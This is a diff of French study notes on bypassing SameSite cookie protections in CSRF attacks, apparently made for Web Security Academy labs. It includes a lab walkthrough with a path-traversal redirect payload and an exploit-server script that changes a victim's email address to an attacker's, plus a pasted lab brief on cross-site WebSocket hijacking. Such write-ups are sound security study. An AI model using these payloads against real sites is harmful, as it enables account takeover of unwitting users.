@@ -97,6 +97,11 @@ document.location = 'https://vulnerable-website.com/account/transfer-payment?rec
 - Si on manipule le gadget pour déclencher une requête secondaire malveillante, on contourne entièrement SameSite.
 - Impossible avec une redirection côté serveur : le navigateur sait que la requête suivante découle d'une requête cross-site et applique les restrictions de cookies.
 
+**Contourner SameSite via des domaines frères vulnérables**
+- Une requête peut être same-site tout en venant d'une origine différente. Auditer toute la surface d'attaque, domaines frères compris.
+- Une faille qui permet de déclencher une requête secondaire arbitraire (XSS, par exemple) sur un domaine frère compromet les défenses de tous les domaines du site.
+- Si le site cible utilise des WebSockets, penser au CSWSH (Cross-Site WebSocket Hijacking) : c'est un CSRF qui vise la phase d'établissement de la connexion WebSocket. Voir le cours WebSockets.
+
 ## Comment détecter
 - 
 
@@ -423,39 +428,35 @@ You can log in to your own account using the following credentials: `wiener:pete
 1. Login `wiener:peter`. Dans Burp, confirmer que le cookie `session` est bien `SameSite=Strict` dans le Set-Cookie initial. Noter la route cible `POST /my-account/change-email` et le champ caché requis du formulaire : `<input required hidden name='submit' value='1'>`.
 
 2. Preuve que la route accepte un GET avec `submit=1`, en Repeater avec le cookie wiener :
-   ```http
-   GET /my-account/change-email?email=sanity@foo.net&submit=1
+
+```http
+GET /my-account/change-email?email=sanity@foo.net&submit=1
    Cookie: session=<wiener>
+
+```
 - Sans submit=1 : 400 "Missing parameter: 'submit'".
 - Avec : 302 Location: /my-account?id=wiener, email changé.
      La route traite donc un GET comme un POST tant que submit=1 est présent.
-
-3. Repérer le gadget de redirection côté client. Visiter un post, cliquer "Post Comment" : on atterrit sur /post/comment/confirmation?postId=<N>. La page charge /resources/js/commentConfirmationRedirect.js et appelle redirectOnConfirmation('/post'). Le script :
-redirectOnConfirmation = (blogPath) => {
-    setTimeout(() => {
-        const url = new URL(window.location);
-        const postId = url.searchParams.get("postId");
-        window.location = blogPath + '/' + postId;
-    }, 3000);
-}
-   La valeur de postId est concaténée brute dans l'URL de redirection, sans échappement de path. On contrôle donc la cible via le paramètre postId.
-
-4. Construire la payload de postId :
+3. Construire la payload de postId :
+```http
    postId=1/../../my-account/change-email?email=hacker%40attacker-exploit.net%26submit=1
    - %26 (au lieu de &) empêche que &submit=1 soit interprété comme un deuxième query param de /post/comment/confirmation. Sans ça, searchParams.get("postId") perd submit=1.
    - Après décodage par searchParams.get, la valeur devient 1/../../my-account/change-email?email=hacker@attacker-exploit.net&submit=1.
    - window.location = '/post/' + postId donne /post/1/../../my-account/change-email?email=hacker@attacker-exploit.net&submit=1, que le navigateur normalise en /my-account/change-email?email=hacker@attacker-exploit.net&submit=1
+```
     
 4. Exploit HTML à déposer sur l'exploit server (responseBody) :
+```html
 <script>
     document.location = "https://<lab-id>.web-security-academy.net/post/comment/confirmation?postId=1/../../my-account/change-email?email=hacker%40attacker-exploit.net%26submit=1";
 </script>
+```
 5. Procédure sur l'exploit server : Store, View exploit pour vérifier que l'email de wiener change (chaîne technique validée), puis Deliver exploit to victim.
 
-## Mes notes
-- 
+### Lab: SameSite Strict bypass via sibling domain
+This lab's live chat feature is vulnerable to cross-site WebSocket hijacking (CSWSH). To solve the lab, log in to the victim's account.
 
-## Liens
-- [[XSS]]
-- [[CORS]]
-- [[Authentication]]
+To do this, use the provided exploit server to perform a CSWSH attack that exfiltrates the victim's chat history to the default Burp Collaborator server. The chat history contains the login credentials in plain text.
+
+If you haven't done so already, we recommend completing our topic on WebSocket vulnerabilities before attempting this lab.
+#### Solution
